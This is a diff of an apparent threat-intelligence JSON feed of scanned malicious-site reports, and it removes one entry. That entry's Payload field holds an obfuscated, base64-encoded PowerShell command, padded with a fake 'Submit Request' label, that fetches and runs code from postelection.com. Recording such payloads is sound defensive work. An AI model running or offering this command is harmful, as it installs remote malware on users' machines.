@@ -2142,18 +2142,5 @@
     ],
     "ReportId": "cmxo990qj16d90omll6fm3m4o",
     "ScannedAt": "2026-12-15T05:22:32.330000+00:00"
-  },
-  {
-    "UrlDomain": "www.labyrinthofenchantment.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxo7gvm015tn0omlktoa0zzj",
-    "ScannedAt": "2026-12-15T04:32:40.020000+00:00"
   }
 ]
